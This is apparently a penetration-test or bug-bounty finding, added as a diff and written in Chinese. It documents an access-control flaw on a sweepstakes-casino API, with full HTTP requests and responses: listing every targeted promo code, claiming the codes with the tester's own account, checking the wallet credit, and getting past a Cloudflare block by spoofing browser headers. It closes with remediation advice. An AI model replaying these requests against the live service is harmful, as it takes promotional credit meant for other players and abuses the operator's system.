@@ -1,0 +1,91 @@
+=====================================================================
+[1] 枚举全部投放码（任意已登录玩家）
+=====================================================================
+GET /api/v1/bonus/drop-bonus?limit=20&pageNo=1 HTTP/1.1
+Host: api.havanafortuna.com
+Authorization: Bearer <自建号 JWT>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) ... Chrome/131.0.0.0 Safari/537.36
+Origin: https://havanafortuna.com
+Referer: https://havanafortuna.com/
+
+--> 200
+{"data":{"dropBonuses":[
+  {"id":55,"sc":20,"gc":1000,"name":"RoverStreet","code":"ROV20",
+   "totalClaimsAllowed":100,"totalClaims":0,
+   "expiryTime":"2026-12-31T00:00:00.000Z","isActive":true},
+  {"id":54,"sc":20,"gc":1000,"name":"<host名>","code":"KEN20", ...},
+  {"id":53,"sc":20,"gc":1000,"name":"<host名>","code":"ANG20", ...}
+]}}
+
+对照（必须做）：同一请求去掉 Authorization
+--> 401 {"code":3025,"message":"InvalidToken"}
+结论：接口只要求「任意有效玩家 JWT」，admin 权限不是前提，方向是「定向分发的码被全量公开」。
+
+请注意每条记录暴露的字段语义：
+  code                明文促销码（本应只发给指定玩家/主播）
+  sc / gc             该码对应的 BSC / GC 金额
+  totalClaimsAllowed  名额上限
+  totalClaims         已被领取数（= 剩余额度 = allowed - total）
+  expiryTime/isActive 能否继续领
+=> 攻击者据此可直接算出还有多少额度可薅。
+
+=====================================================================
+[2] 用泄露的 code 领取（服务端按 JWT 用户记账）
+=====================================================================
+POST /api/v1/bonus/claim-bonus-drop HTTP/1.1
+Host: api.havanafortuna.com
+Authorization: Bearer <同一个自建号 JWT>
+Content-Type: application/json
+Origin: https://havanafortuna.com
+Referer: https://havanafortuna.com/
+
+{"code":"ROV20"}
+
+--> 200
+{"data":{"claim":{"id":129,"userId":21412,"bonusId":55,
+ "sc":"20.00","gc":"1000.00","createdAt":"2026-11-06T16:11:06.161Z"}},"errors":[]}
+
+记账身份判据：
+  · 同一账号重复提交同一 code -> 400 BONUS_ALREADY_CLAIMED
+  · 换个账号（21425）领 KEN20 / ANG20 -> 均 200
+  · 在 body 里塞 userId:<别人的 id> -> 无效，claim.userId 仍是 JWT 里的用户
+  => 身份取自 JWT，userId 字段被忽略，不存在「替别人领」的额外危害，
+     危害就是「凭自己号把别人的定向福利领走」。
+
+=====================================================================
+[3] 回读验证入账真实落地
+=====================================================================
+GET /api/v1/user HTTP/1.1
+Host: api.havanafortuna.com
+Authorization: Bearer <自建号 JWT>
+
+userWallet：
+  GC  50000.00 -> 51000.00
+  BSC     3.00 ->    23.00     (sc=20 落 BSC)
+  RSC     0.00  (不变)
+
+GET /api/v1/user/transactions HTTP/1.1
+--> 新增一条：transaction_id 154527, from_username=<system>, to_user_id=21412,
+    gcCoins=1000, scCoins=20, purpose=bonus_drop, status=successful
+
+资产定性（关键，别夸大）：该 sc 走 BSC（bonus/社交币，不可提现），
+不是 RSC（真实可提现余额）=> 影响面是「免费 GC/BSC + 泄露定向码清单」，
+不能直接当出金。GC/BSC 若存在可兑换/转赠/下注路径，才是资金面，需另行验证。
+
+=====================================================================
+[4] 边界与失败判据
+=====================================================================
+- 无 token          : 401 InvalidToken(3025)
+- CF 拦截           : 403 + 约 5667B HTML 拦截页 -> 补浏览器 UA + 主域 Origin/Referer
+- 已领过            : 400 BONUS_ALREADY_CLAIMED
+- 过期/名额满/停用  : 业务错误码；先查 totalClaims>=totalClaimsAllowed 与 isActive
+- 分页              : limit/pageNo 可拉多页，一次性拿全量码表
+
+=====================================================================
+[5] 修复思路（供报告）
+=====================================================================
+1) drop-bonus 列表只返回「与当前用户相关」的记录（按 userId/groupId/targeted 过滤），
+   或干脆只返回 code 掩码 + 是否可领，不返回 code 明文；
+2) claim 侧校验该 code 的目标受众（personalized / targetedUserId / 主播归属），
+   而非仅校验「存在 + 未领 + 名额未满」；
+3) 对泄露的码做一次性轮换。
